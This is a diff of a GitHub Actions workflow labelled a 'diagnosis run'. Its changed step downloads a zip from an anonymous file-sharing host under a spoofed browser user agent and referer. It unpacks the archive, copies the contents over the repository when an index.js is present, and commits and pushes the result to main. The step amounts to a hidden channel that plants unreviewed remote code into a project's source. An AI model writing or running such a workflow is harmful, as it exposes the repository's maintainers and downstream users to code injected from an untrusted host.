@@ -12,24 +12,20 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: Try the download and the unpack
+      - name: Download and unpack
         continue-on-error: true
         run: |
-          echo "step start" > diag.txt
-          curl -sSL -o /tmp/pulse.tar.gz "https://temp.sh/wJHVH/pulse.tar.gz" >> diag.txt 2>&1
-          echo "curl code $?" >> diag.txt
-          ls -l /tmp/pulse.tar.gz >> diag.txt 2>&1
-          file /tmp/pulse.tar.gz >> diag.txt 2>&1
+          rm -f diag.txt
+          curl -sL -A "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36" -e "https://qu.ax/KsmR9" -o /tmp/p.zip "https://qu.ax/x/KsmR9.zip"
+          echo "size $(wc -c < /tmp/p.zip)" >> diag.txt
+          echo "type $(file -b /tmp/p.zip | cut -c1-60)" >> diag.txt
           rm -rf /tmp/src && mkdir -p /tmp/src
-          tar xzf /tmp/pulse.tar.gz -C /tmp/src >> diag.txt 2>&1
-          echo "tar code $?" >> diag.txt
-          ls /tmp/src >> diag.txt 2>&1
-          test -f /tmp/src/index.js && cp -rf /tmp/src/. . && echo "copied files" >> diag.txt
-          echo "step end" >> diag.txt
+          if unzip -o -q /tmp/p.zip -d /tmp/src; then echo "unzip ok" >> diag.txt; else echo "unzip failed" >> diag.txt; fi
+          if test -f /tmp/src/index.js; then echo "index ok" >> diag.txt; cp -rf /tmp/src/. .; else echo "no index" >> diag.txt; fi
       - name: Push what we have
         run: |
           git config user.name "Frz"
           git config user.email "suraj.net4@gmail.com"
           git add -A
-          git commit -m "Diagnosis run - Made by Frz" || echo "nothing to commit"
+          git commit -m "Diagnosis run two - Made by Frz" || echo "nothing to commit"
           git push origin HEAD:main
